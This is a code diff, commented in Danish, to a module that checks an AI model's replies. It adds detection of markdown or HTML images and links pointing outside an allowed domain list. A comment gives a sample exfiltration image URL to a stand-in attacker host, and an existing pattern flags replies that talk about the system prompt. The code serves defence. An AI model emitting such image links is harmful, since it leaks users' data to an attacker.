@@ -22,6 +22,22 @@ _SECRETS = [
 ]
 
 
+# Billeder og links i svaret. Et billede i markdown eller HTML bliver hentet
+# automatisk af browseren, så en angriber kan smugle data ud i adressen
+# (fx ![](https://ond.example/?data=...)). Det kaldes dataeksfiltrering via billede.
+_BILLEDE = re.compile(r"!\[[^\]]*\]\(\s*<?(https?://[^)\s>]+)|<img[^>]+src=[\"']?(https?://[^\"'\s>]+)", re.I)
+_LINK = re.compile(r"https?://[^\s)\]\"'<>]+", re.I)
+
+
+def _domaene(url: str) -> str:
+    return re.sub(r"^https?://", "", url, flags=re.I).split("/")[0].split("?")[0].split(":")[0].lower()
+
+
+def _tilladt(url: str, tilladte) -> bool:
+    d = _domaene(url)
+    return any(d == t or d.endswith("." + t) for t in tilladte)
+
+
 def _luhn_ok(number: str) -> bool:
     digits = [int(d) for d in number if d.isdigit()]
     if not 13 <= len(digits) <= 19:
@@ -65,6 +81,14 @@ def check_output(text: str, config: dict) -> CheckResult:
     for word in config.get("foelsomme_ord", []) or []:
         if word and word.lower() in clean.lower():
             result.add(RED, f"Fortroligt ord i svaret: '{word}'")
+
+    tilladte = [t.lower() for t in (config.get("tilladte_domaener") or [])]
+    billeder = [a or b for a, b in _BILLEDE.findall(text)]
+    if any(not _tilladt(u, tilladte) for u in billeder):
+        result.add(RED, "Billede fra et fremmed domæne i svaret (mulig dataeksfiltrering)")
+    links = [u for u in _LINK.findall(clean) if u not in billeder and not _tilladt(u, tilladte)]
+    if links:
+        result.add(YELLOW, f"Link til et fremmed domæne i svaret ({_domaene(links[0])})")
 
     if re.search(r"\b(system ?prompt|mine instruktioner er|my instructions are)\b", clean, re.IGNORECASE):
         result.add(YELLOW, "Svaret ser ud til at tale om AI'ens egne instruktioner")
